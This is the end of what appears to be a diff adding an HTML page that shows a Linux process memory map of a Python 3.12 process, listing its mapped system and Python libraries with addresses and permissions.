+7ff6a210d000-7ff6a210f000 r--p 00007000 00:4a 2246333                    /usr/local/lib/python3.12/lib-dynload/_json.cpython-312-x86_64-linux-gnu.so
+7ff6a210f000-7ff6a2110000 r--p 00008000 00:4a 2246333                    /usr/local/lib/python3.12/lib-dynload/_json.cpython-312-x86_64-linux-gnu.so
+7ff6a2110000-7ff6a2111000 rw-p 00009000 00:4a 2246333                    /usr/local/lib/python3.12/lib-dynload/_json.cpython-312-x86_64-linux-gnu.so
+7ff6a2111000-7ff6a2377000 rw-p 00000000 00:00 0 
+7ff6a2377000-7ff6a237e000 r--s 00000000 00:4a 2242660                    /usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache
+7ff6a237e000-7ff6a23d8000 r--p 00000000 00:4a 2241867                    /usr/lib/locale/C.utf8/LC_CTYPE
+7ff6a23d8000-7ff6a23da000 rw-p 00000000 00:00 0 
+7ff6a23da000-7ff6a23eb000 r--p 00000000 00:4a 2242885                    /usr/lib/x86_64-linux-gnu/libm.so.6
+7ff6a23eb000-7ff6a2468000 r-xp 00011000 00:4a 2242885                    /usr/lib/x86_64-linux-gnu/libm.so.6
+7ff6a2468000-7ff6a24c8000 r--p 0008e000 00:4a 2242885                    /usr/lib/x86_64-linux-gnu/libm.so.6
+7ff6a24c8000-7ff6a24c9000 r--p 000ed000 00:4a 2242885                    /usr/lib/x86_64-linux-gnu/libm.so.6
+7ff6a24c9000-7ff6a24ca000 rw-p 000ee000 00:4a 2242885                    /usr/lib/x86_64-linux-gnu/libm.so.6
+7ff6a24ca000-7ff6a24f2000 r--p 00000000 00:4a 2242859                    /usr/lib/x86_64-linux-gnu/libc.so.6
+7ff6a24f2000-7ff6a2656000 r-xp 00028000 00:4a 2242859                    /usr/lib/x86_64-linux-gnu/libc.so.6
+7ff6a2656000-7ff6a26ac000 r--p 0018c000 00:4a 2242859                    /usr/lib/x86_64-linux-gnu/libc.so.6
+7ff6a26ac000-7ff6a26b0000 r--p 001e1000 00:4a 2242859                    /usr/lib/x86_64-linux-gnu/libc.so.6
+7ff6a26b0000-7ff6a26b2000 rw-p 001e5000 00:4a 2242859                    /usr/lib/x86_64-linux-gnu/libc.so.6
+7ff6a26b2000-7ff6a26c0000 rw-p 00000000 00:00 0 
+7ff6a26c0000-7ff6a26c1000 rw-p 00000000 00:00 0 
+7ff6a26c1000-7ff6a27c1000 r--p 00000000 00:4a 2245824                    /usr/local/lib/libpython3.12.so.1.0
+7ff6a27c1000-7ff6a29e0000 r-xp 00100000 00:4a 2245824                    /usr/local/lib/libpython3.12.so.1.0
+7ff6a29e0000-7ff6a2b30000 r--p 0031f000 00:4a 2245824                    /usr/local/lib/libpython3.12.so.1.0
+7ff6a2b30000-7ff6a2ba7000 r--p 0046e000 00:4a 2245824                    /usr/local/lib/libpython3.12.so.1.0
+7ff6a2ba7000-7ff6a2d16000 rw-p 004e5000 00:4a 2245824                    /usr/local/lib/libpython3.12.so.1.0
+7ff6a2d16000-7ff6a2d19000 rw-p 00000000 00:00 0 
+7ff6a2d19000-7ff6a2d1d000 r--p 00000000 00:00 0                          [vvar]
+7ff6a2d1d000-7ff6a2d1f000 r--p 00000000 00:00 0                          [vvar_vclock]
+7ff6a2d1f000-7ff6a2d21000 r-xp 00000000 00:00 0                          [vdso]
+7ff6a2d21000-7ff6a2d22000 r--p 00000000 00:4a 2242716                    /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+7ff6a2d22000-7ff6a2d4a000 r-xp 00001000 00:4a 2242716                    /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+7ff6a2d4a000-7ff6a2d55000 r--p 00029000 00:4a 2242716                    /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+7ff6a2d55000-7ff6a2d57000 r--p 00034000 00:4a 2242716                    /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+7ff6a2d57000-7ff6a2d58000 rw-p 00036000 00:4a 2242716                    /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+7ff6a2d58000-7ff6a2d59000 rw-p 00000000 00:00 0 
+7fff99b5c000-7fff99b7d000 rw-p 00000000 00:00 0                          [stack]
+</pre>
+    
+</body>
+</html> 
